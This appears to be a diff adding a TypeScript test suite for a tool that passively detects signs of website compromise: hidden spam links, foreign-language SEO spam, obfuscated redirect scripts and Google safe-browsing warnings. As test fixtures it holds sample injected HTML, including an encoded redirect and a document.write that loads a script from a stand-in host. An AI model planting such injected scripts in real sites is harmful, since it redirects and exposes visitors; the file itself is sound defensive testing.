@@ -1,0 +1,83 @@
+/* ============================================================
+   SIGNS OF A COMPROMISE (2026-12-06, feat/site-compromise-signals): Google's warning, hidden spam links / text, redirect scripts.
+   Pins: each is HIGH with the evidence quoted; wording is factual (never "hacked"); a normal site (hidden mobile menu, language redirect,
+   a casino's own page) is NOT flagged; no Google key = "not run", never a claim; the key goes in a header, never a URL; passive.
+
+   Run: npx tsx scripts/site-compromise.test.ts
+   ============================================================ */
+import fs from 'node:fs';
+import path from 'node:path';
+import { baseDomain, findHiddenSpam, findRedirectScripts, googleWarningFinding } from '../src/lib/siteCompromise.ts';
+import { assessSiteRisk, siteRiskColumns, type SiteRiskInput } from '../src/lib/siteRisk.ts';
+
+const ROOT = path.resolve(import.meta.dirname, '..');
+const read = (p: string) => fs.readFileSync(path.join(ROOT, p), 'utf8').replace(/\r\n/g, '\n');
+let failures = 0;
+function ok(cond: unknown, label: string) {
+  if (cond) console.log(`  PASS ${label}`);
+  else { failures++; console.log(`  FAIL ${label}`); }
+}
+
+const HEADERS = { 'strict-transport-security': 'x', 'x-content-type-options': 'nosniff', 'x-frame-options': 'DENY', 'content-security-policy': 'x', 'referrer-policy': 'x' };
+const base = (html: string, over: Partial<SiteRiskInput> = {}): SiteRiskInput => ({
+  homeUrl: 'https://smithplumbing.co.uk/', finalUrl: 'https://smithplumbing.co.uk/', responded: true, status: 200, blocked: false, html, headers: HEADERS, ms: 500, checkedAt: '2026-12-06T10:00:00.000Z', ...over,
+});
+
+const SPAM_HTML = `<html lang="en-GB"><body><h1>Smith Plumbing</h1><p>Call us</p>
+<div style="position:absolute;left:-9999px"><a href="https://cheap-viagra-shop.example/buy">Buy Viagra online</a> <a href="https://best-online-casino.example/">online casino bonus</a></div>
+</body></html>`;
+
+console.log('hidden spam');
+let f = findHiddenSpam(SPAM_HTML);
+ok(f.length === 1 && f[0].kind === 'hidden_spam' && f[0].text === 'The homepage contains hidden links to pharmacy and casino or betting that a visitor cannot see.', 'hidden links to pharmacy + casino sites: factual line');
+ok(f[0].evidence.includes('Buy Viagra online') && f[0].evidence.includes('left:-9999px') && f[0].evidence.includes('cheap-viagra-shop.example'), 'evidence quotes the hidden text, the style and the link host');
+ok(findHiddenSpam('<div style="display:none"><a href="/about">About us</a><a href="/contact">Contact</a></div>').length === 0, 'a hidden mobile menu with normal links is NOT flagged');
+ok(findHiddenSpam('<html><body><h1>Lucky Star Casino</h1><a href="/casino-games">Casino games</a><p>Slots and poker</p></body></html>').length === 0, 'a visible casino business page is NOT flagged (only hidden blocks count)');
+ok(findHiddenSpam('<span style="display:none">payday loans cheap payday loan online</span>').length === 1, 'hidden plain text of loan spam is flagged, as text');
+ok(findHiddenSpam('<span style="display:none">payday loans</span>')[0].text.includes('hidden text'), '...worded as text, not links');
+const JP = '<html lang="en"><head><title>Smith Plumbing</title></head><body><p>' + 'ブランドコピー品激安通販専門店ルイヴィトン財布コピーシャネル'.repeat(2) + '</p></body></html>';
+f = findHiddenSpam(JP);
+ok(f.length === 1 && f[0].id === 'japanese-text' && /Japanese characters although the page is not in Japanese/.test(f[0].text) && f[0].evidence.includes('ブランド'), 'Japanese text on an English page is flagged with the text quoted');
+ok(findHiddenSpam(JP.replace('lang="en"', 'lang="ja"')).length === 0, 'a Japanese-language page is not flagged');
+ok(findHiddenSpam('<html lang="en"><body>Sushi 寿司 ラーメン</body></html>').length === 0, 'a few Japanese words (a restaurant menu) are not flagged');
+
+console.log('redirect scripts');
+ok(findRedirectScripts('<script>window.location="https://spam-site.example/land";</script>', 'smithplumbing.co.uk').length === 1, 'an unconditional redirect to another site is flagged');
+const obf = findRedirectScripts('<script>var u=atob("aHR0cHM6Ly9zcGFt");window.location.href=u;</script>', 'smithplumbing.co.uk');
+ok(obf.length === 1 && obf[0].text.includes('hides where it sends visitors') && obf[0].evidence.includes('atob('), 'a redirect to an encoded address is flagged, script quoted');
+ok(findRedirectScripts('<script>document.write(unescape("%3Cscript src=%27http://x.example/a.js%27%3E%3C/script%3E"));</script>', 'a.co.uk').length === 1, 'a script writing an encoded script is flagged');
+ok(findRedirectScripts('<meta http-equiv="refresh" content="0;url=https://other-domain.example/x">', 'smithplumbing.co.uk').length === 1, 'an instant meta refresh to another site is flagged');
+ok(findRedirectScripts('<meta http-equiv="refresh" content="0;url=https://www.smithplumbing.co.uk/home">', 'smithplumbing.co.uk').length === 0, 'a meta refresh within the same site is not');
+ok(findRedirectScripts('<script>if (navigator.language==="fr") { window.location = "https://smith.fr/"; }</script>', 'smithplumbing.co.uk').length === 0, 'a language redirect inside an if is not');
+ok(findRedirectScripts('<script>window.location = "/new-page";</script>', 'smithplumbing.co.uk').length === 0, 'a redirect inside the site is not');
+ok(findRedirectScripts('<script>function go(){ window.location = "https://booking.example/"; }</script>', 'smithplumbing.co.uk').length === 0, 'a redirect inside a function (a button) is not');
+ok(baseDomain('www.smithplumbing.co.uk') === 'smithplumbing.co.uk' && baseDomain('shop.example.com') === 'example.com', 'base domain');
+
+console.log('Google warning');
+const g = googleWarningFinding('smithplumbing.co.uk', { threats: ['MALWARE', 'SOCIAL_ENGINEERING'] }, '2026-12-06T10:00:00Z');
+ok(g?.text === 'Google shows a warning on this site (flagged for malware and deceptive content (phishing)).' && g.evidence.includes('MALWARE, SOCIAL_ENGINEERING') && g.evidence.includes('2026-12-06'), 'Google warning: factual line, threat types and date quoted');
+ok(googleWarningFinding('a.co.uk', { threats: [] }, '2026-12-06T10:00:00Z') === null && googleWarningFinding('a.co.uk', null, '2026-12-06T10:00:00Z') === null, 'clear or not run = no finding');
+
+console.log('in the risk');
+let r = assessSiteRisk(base(SPAM_HTML));
+ok(r.level === 'high' && r.findings[0].kind === 'hidden_spam' && r.findings[0].level === 'high', 'hidden spam makes the site HIGH risk');
+r = assessSiteRisk(base('<html><body>ok</body></html>', { webRisk: { threats: ['MALWARE'] } }));
+ok(r.level === 'high' && r.findings[0].id === 'google-warning' && r.checks?.webRisk === 'flagged', 'a Google warning makes it HIGH, check recorded as flagged');
+r = assessSiteRisk(base('<html><body>ok</body></html>', { webRisk: { threats: [] } }));
+ok(r.level === 'low' && r.checks?.webRisk === 'clear', 'Google clear is recorded as clear');
+r = assessSiteRisk(base('<html><body>ok</body></html>'));
+ok(r.checks?.webRisk === 'not_run' && r.level === 'low', 'no lookup = not run, nothing said');
+r = assessSiteRisk(base(SPAM_HTML, { blocked: true, status: 403 }));
+ok(r.findings.length === 0, 'a page that blocked OUR check is not scanned for spam');
+ok(!/hack|compromis|infect/i.test(JSON.stringify(assessSiteRisk(base(SPAM_HTML, { webRisk: { threats: ['MALWARE'] } })).findings.map((x) => x.text))), 'no finding text says hacked / compromised / infected');
+ok((siteRiskColumns(r).site_risk_findings as { checks: unknown }).checks !== undefined, 'the stored findings carry which checks ran');
+
+console.log('wiring (passive)');
+const fetchSrc = read('supabase/functions/_shared/site-risk-fetch.ts');
+ok(fetchSrc.includes('GOOGLE_WEB_RISK_API_KEY') && fetchSrc.includes('X-Goog-Api-Key') && !/uris:search\?[^`"']*key=/.test(fetchSrc), 'the Google key is read from an env secret and sent in a header, never in the URL');
+ok(/if \(!key\) return null/.test(fetchSrc), 'no key = the lookup is off');
+ok(fetchSrc.includes('WEB_RISK_MAX_PER_INVOCATION'), 'a per-run cap on Google calls');
+ok(!/wp-login|wp-admin|xmlrpc/i.test(fetchSrc + read('src/lib/siteCompromise.ts').replace(/\/\*[\s\S]*?\*\//g, '')), 'no login / admin paths are touched');
+
+console.log(failures ? `\n${failures} FAILED` : '\nall passed');
+process.exit(failures ? 1 : 0);
